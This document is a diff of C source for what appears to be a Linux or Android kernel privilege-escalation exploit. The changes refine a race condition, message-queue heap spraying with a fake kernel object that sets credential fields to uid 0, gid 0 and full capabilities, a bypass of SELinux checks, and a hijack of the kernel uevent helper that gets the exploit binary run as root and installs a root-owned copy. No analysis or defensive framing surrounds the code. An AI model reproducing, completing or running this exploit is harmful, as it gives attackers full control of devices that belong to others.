@@ -372,39 +372,55 @@ static int cm_helper_mode(int argc, char **argv)
 
 	if (argc < 2)
 		return 0;
-	if (strcmp(argv[1], "uevent") != 0 && strcmp(argv[1], "add") != 0)
+	if (strcmp(argv[1], "uevent") != 0 && strcmp(argv[1], "add") != 0 &&
+	    strcmp(argv[1], "change") != 0 && strcmp(argv[1], "bind") != 0)
 		return 0;
-	in = open("/proc/self/exe", O_RDONLY | O_CLOEXEC);
-	if (in < 0)
-		_exit(1);
-	got = read(in, buffer, sizeof(buffer));
-	close(in);
-	if (got <= 0)
-		_exit(1);
-	out = open(CM_ROOT_HELPER_PATH, O_WRONLY | O_CREAT | O_TRUNC |
-		   O_CLOEXEC, 0700);
-	if (out < 0)
-		_exit(1);
-	if (write(out, buffer, (size_t)got) != got)
-		_exit(1);
-	close(out);
-	(void)chmod(CM_ROOT_HELPER_PATH, CM_ROOT_HELPER_MODE);
-	(void)chown(CM_ROOT_HELPER_PATH, 0, 0);
-	_exit(0);
+	{
+		char self[PATH_MAX];
+		char target[PATH_MAX];
+		ssize_t slen;
+
+		slen = readlink("/proc/self/exe", self, sizeof(self) - 1);
+		if (slen <= 0)
+			_exit(1);
+		self[slen] = 0;
+		if (snprintf(target, sizeof(target), "%s.real", self) >=
+		    (int)sizeof(target))
+			_exit(1);
+		in = open(self, O_RDONLY | O_CLOEXEC);
+		if (in < 0)
+			_exit(1);
+		got = read(in, buffer, sizeof(buffer));
+		close(in);
+		if (got <= 0)
+			_exit(1);
+		out = open(target, O_WRONLY | O_CREAT | O_TRUNC |
+			   O_CLOEXEC, 0700);
+		if (out < 0)
+			_exit(1);
+		if (write(out, buffer, (size_t)got) != got) {
+			close(out);
+			_exit(1);
+		}
+		close(out);
+		(void)chmod(target, CM_ROOT_HELPER_MODE);
+		(void)chown(target, 0, 0);
+		_exit(0);
+	}
 }
 
 static void cm_run_uevent_chain(void)
 {
 	char helper[PATH_MAX];
+	char self[PATH_MAX];
 	ssize_t length;
 	int fd;
 
-	length = readlink("/proc/self/exe", g_self_path,
-			  sizeof(g_self_path) - 1);
+	length = readlink("/proc/self/exe", self, sizeof(self) - 1);
 	if (length <= 0)
 		return;
-	g_self_path[length] = 0;
-	if (snprintf(helper, sizeof(helper), "|%s uevent", g_self_path) >=
+	self[length] = 0;
+	if (snprintf(helper, sizeof(helper), "|%s", self) >=
 	    (int)sizeof(helper))
 		return;
 	fd = open(CM_UEVENT_HELPER, O_WRONLY | O_CLOEXEC);
@@ -534,12 +550,9 @@ static void *cm_victim_main(void *opaque)
 			if (atomic_compare_exchange_strong(&g_shared.winner_pid,
 							   &expected, owner)) {
 				(void)cm_read_root_file();
-				if (cm_selinux_post()) {
-					cm_run_uevent_chain();
-					atomic_store(&g_shared.stage_one_done, 1);
-				} else {
-					atomic_store(&g_shared.stage_one_done, 1);
-				}
+				(void)cm_selinux_post();
+				cm_run_uevent_chain();
+				atomic_store(&g_shared.stage_one_done, 1);
 			}
 			for (;;)
 				pause();
@@ -1158,26 +1171,20 @@ static void cm_drain_guard(struct cm_pair *pair)
 		(void)recv(pair->rx, buffer, sizeof(buffer), MSG_DONTWAIT);
 }
 
-static void cm_put_u32(unsigned char *data, size_t off, uint32_t value)
-{
-	memcpy(data + off, &value, sizeof(value));
-}
 
 static void cm_put_u64(unsigned char *data, size_t off, uint64_t value)
 {
 	memcpy(data + off, &value, sizeof(value));
 }
 
-static void cm_build_fake(struct cm_message *message, size_t text_len)
+static void cm_build_fake(struct cm_message *message)
 {
 	const size_t fake = CM_FAKE_OBJECT_OFFSET;
 	const uint64_t caps = CM_CAP_FULLSET;
 	uint64_t security = CM_STOCK_SECURITY + g_slide;
 
 	memset(message, 0, sizeof(*message));
-	cm_put_u64((unsigned char *)message, CM_MSG_MSG_TYPE_OFFSET, 1U);
-	cm_put_u64((unsigned char *)message, CM_MSG_MSG_HEADER,
-		   (uint64_t)text_len);
+	message->type = 1;
 	cm_put_u64(message->text, fake + CM_OFF_CRED_USAGE, 3U);
 	cm_put_u64(message->text, fake + CM_OFF_CRED_UID, 0);
 	cm_put_u64(message->text, fake + CM_OFF_CRED_GID, 0);
@@ -1229,7 +1236,7 @@ static int cm_spray_cpu(int cpu)
 	int sent = 0;
 	int i;
 
-	cm_build_fake(&message, sizeof(message.text));
+	cm_build_fake(&message);
 	for (i = 0; i < CM_MSGS_PER_CPU; i++) {
 		int queue = first_queue + i / CM_MSGS_PER_QUEUE;
 
